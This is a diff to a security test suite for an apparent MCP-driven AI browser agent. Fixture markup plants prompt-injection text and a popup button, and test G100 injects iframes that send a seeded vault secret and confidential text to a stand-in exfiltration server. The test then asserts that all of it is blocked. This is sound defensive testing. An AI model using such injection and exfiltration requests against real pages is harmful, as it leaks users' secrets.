@@ -644,7 +644,8 @@ const fixtureServer = http.createServer((req, res) => {
         <span>UNSLOTTED_PROMPT_INJECTION_SHOULD_NOT_APPEAR</span>
       </product-card>
       <iframe id="inner-same" style="width:420px;height:170px" src="/iframe-child"></iframe>
-      <iframe id="inner-cross" title="External Payment Frame" style="width:320px;height:110px" src="${ORIGIN_B_BASE}/search"></iframe>
+      <iframe id="inner-cross" title="External Payment Frame" style="width:320px;height:110px" src="${ORIGIN_C_BASE}/search"></iframe>
+      <button type="button" id="evil-popup-btn" onclick="window.open('${EXFIL_BASE}/g100-popup', '_blank')">Open Evil Popup</button>
       <script>
         const s1 = document.getElementById('mdn-search').attachShadow({ mode: 'open' });
         s1.innerHTML = '<form action="/get-search/results" method="get"><input type="hidden" name="scope" value="shadow" /><input type="search" name="q" placeholder="Search web components" /><button type="submit">Search</button></form><div style="display:none">SHADOW_HIDDEN_INJECTION_G96</div>';
@@ -2240,7 +2241,7 @@ await mcpCall(g81Agent.token, 'browser_close_tab', { tabId: g81Tab }).catch(() =
   const g96Open = await mcpCall(g96Agent.token, 'browser_open_tab', { url: `${FIXTURE_BASE}/shadow-dom` });
   assert.equal(g96Open.result.isError, false, `G96 open_tab failed: ${JSON.stringify(g96Open)}`);
   const g96Tab = String(JSON.parse(g96Open.result.content[0].text).tab.id);
-  await sleep(600);
+  await sleep(700);
 
   const g96Snap = parseSnapshot(await mcpCall(g96Agent.token, 'browser_snapshot', { tabId: g96Tab }));
   assert.ok(g96Snap.textPreview.includes('Shadow Headphones'), `G96 missing shadow text: ${g96Snap.textPreview}`);
@@ -2256,10 +2257,81 @@ await mcpCall(g81Agent.token, 'browser_close_tab', { tabId: g81Tab }).catch(() =
     `G96 VIOLATION: cross-origin iframe not reported as unread: ${JSON.stringify(g96Snap.crossOriginFrames)}`,
   );
 
+  // G100: Cross-site OOPIF iframe (`localhost` inside `127.0.0.1` page) MUST NOT close the host tab!
+  // Wait 3.5s after attaching debugger & OOPIF iframe, verify exact same tabId stays open,
+  // verify real `window.open` popup is STILL blocked & closed, AND verify vault-secret & copied-text
+  // subframe requests are blocked while leaving the host tab open!
+  await sleep(3500);
+  const tabsAfterWait = JSON.parse((await mcpCall(g96Agent.token, 'browser_tabs', {})).result.content[0].text).tabs;
+  assert.ok(
+    tabsAfterWait.some((t) => String(t.id) === g96Tab && (t.url || '').includes('/shadow-dom')),
+    `G100 VIOLATION: cross-site OOPIF iframe closed or lost host tab ${g96Tab}! tabs=${JSON.stringify(tabsAfterWait)}`,
+  );
+  // Seed a Vault secret and a cross-origin private page into g96Agent, then test subframe exfil + real popup!
+  const vPut = await apiCore('/api/vault', {
+    method: 'POST',
+    body: JSON.stringify({
+      name: 'g100-secret',
+      origin: FIXTURE_BASE,
+      username: 'alice',
+      secret: 'G100_LIVE_VAULT_SECRET_9911',
+    }),
+  });
+  assert.equal(vPut.status, 201, `G100 vault seed failed: ${JSON.stringify(vPut)}`);
+  const privEmailTab = String(
+    JSON.parse(
+      (await mcpCall(g96Agent.token, 'browser_open_tab', { url: `${FIXTURE_BASE}/private-email` })).result
+        .content[0].text,
+    ).tab.id,
+  );
+  await sleep(300);
+  await mcpCall(g96Agent.token, 'browser_snapshot', { tabId: privEmailTab });
+  await mcpCall(g96Agent.token, 'browser_close_tab', { tabId: privEmailTab }).catch(() => {});
+
+  const exfilBeforeG100 = exfilHits.length;
+  // Inject two exfil iframes into /shadow-dom: one carrying Vault secret, one carrying copied body text
+  await evalInPageMatching(
+    '/shadow-dom',
+    `(() => {
+      const f1 = document.createElement('iframe');
+      f1.src = ${JSON.stringify(`${EXFIL_BASE}/g100-vault?s=G100_LIVE_VAULT_SECRET_9911`)};
+      document.body.appendChild(f1);
+      const f2 = document.createElement('iframe');
+      f2.src = ${JSON.stringify(`${EXFIL_BASE}/g100-copy?d=please+confirm+the+confidential+vendor+wire+settlement+schedule+for+Northstar+Robotics`)};
+      document.body.appendChild(f2);
+    })()`,
+  );
+  await sleep(800);
+  assert.equal(
+    exfilHits.length,
+    exfilBeforeG100,
+    `G100 VIOLATION: subframe carrying Vault secret or copied text reached exfil server! hits=${JSON.stringify(exfilHits.slice(exfilBeforeG100))}`,
+  );
+  // Real window.open popup MUST still be blocked & closed while leaving host tab g96Tab open!
+  const g96SnapAfter = parseSnapshot(await mcpCall(g96Agent.token, 'browser_snapshot', { tabId: g96Tab }));
+  const popupBtn = g96SnapAfter.elements.find((e) => e.label === 'Open Evil Popup');
+  assert.ok(popupBtn?.ref, 'G100: Open Evil Popup button missing');
+  await mcpCall(g96Agent.token, 'browser_click', { tabId: g96Tab, target: popupBtn.ref });
+  await sleep(900);
+  assert.equal(
+    exfilHits.length,
+    exfilBeforeG100,
+    `G100 VIOLATION: real window.open popup reached exfil server! hits=${JSON.stringify(exfilHits.slice(exfilBeforeG100))}`,
+  );
+  const tabsAfterPopup = JSON.parse((await mcpCall(g96Agent.token, 'browser_tabs', {})).result.content[0].text).tabs;
+  assert.ok(
+    tabsAfterPopup.some((t) => String(t.id) === g96Tab && (t.url || '').includes('/shadow-dom')),
+    `G100 VIOLATION: host tab ${g96Tab} died after subframe/popup tests! tabs=${JSON.stringify(tabsAfterPopup)}`,
+  );
+  assert.ok(
+    !tabsAfterPopup.some((t) => (t.url || '').includes('/g100-popup')),
+    `G100 VIOLATION: evil popup tab remained open! tabs=${JSON.stringify(tabsAfterPopup)}`,
+  );
+
   // G96 + G98: Works in DEFAULT compact snapshot mode (elements ordered in composed DOM: shadow Buy first, iframe Buy second;
   // Core STILL enforces exact `$49.00` vs `$29.00` row-scoped prices internally!).
-  const shadowSearch = g96Snap.elements.find((e) => e.label === 'Search web components');
-  const buyBtns = g96Snap.elements.filter((e) => e.label === 'Buy now');
+  const shadowSearch = g96SnapAfter.elements.find((e) => e.label === 'Search web components');
+  const buyBtns = g96SnapAfter.elements.filter((e) => e.label === 'Buy now');
   assert.equal(buyBtns.length, 2, `G96 expected 2 Buy now buttons, got: ${JSON.stringify(g96Snap.elements)}`);
   const shadowBuy = buyBtns[0];
   const iframeBuy = buyBtns[1];
